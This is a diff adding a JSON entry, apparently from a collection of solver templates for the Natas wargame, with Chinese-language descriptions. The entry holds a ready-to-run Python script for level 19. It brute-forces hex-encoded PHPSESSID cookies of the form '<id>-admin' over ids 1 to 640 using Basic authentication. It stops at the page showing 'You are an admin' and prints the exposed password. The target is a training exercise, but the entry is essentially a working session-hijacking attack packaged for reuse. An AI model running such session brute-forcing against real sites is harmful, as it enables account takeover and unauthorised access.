@@ -1,0 +1,7 @@
+{
+  "id": "natas-hex-session-brute-exec",
+  "title": "Natas19 十六进制会话爆破：PHPSESSID=hex(\"<id>-admin\")",
+  "purpose": "natas19 的 session id 是 bin2hex(\"<rand id>-<username>\")；遍历 1..640 拼 admin 的 hex 会话。",
+  "code": "# NATAS_HEX_SESSION_BRUTE_EXEC: session id = hex(\"<id>-<user>\")，爆破 1..maxid 的 admin\nimport base64\nimport binascii\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nMAXID = __MAXID__\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\nfor sid_num in range(1, MAXID + 1):\n    sid = binascii.hexlify(f\"{sid_num}-admin\".encode()).decode()\n    resp = session.get(BASE + \"index.php\",\n                       cookies={\"PHPSESSID\": sid}, timeout=10)\n    if \"You are an admin\" in resp.text:\n        print(\"SID\", sid_num, sid, flush=True)\n        print(\"RESULT:\", re.findall(r\"[A-Za-z0-9]{32}\", resp.text), flush=True)\n        print(resp.text, flush=True)\n        break\nelse:\n    print(\"NO_ADMIN_SESSION\", flush=True)\n",
+  "note": "只对 natas19 模式、源码出现 bin2hex/PHPSESSID 时执行一次；maxid 默认 640。"
+}
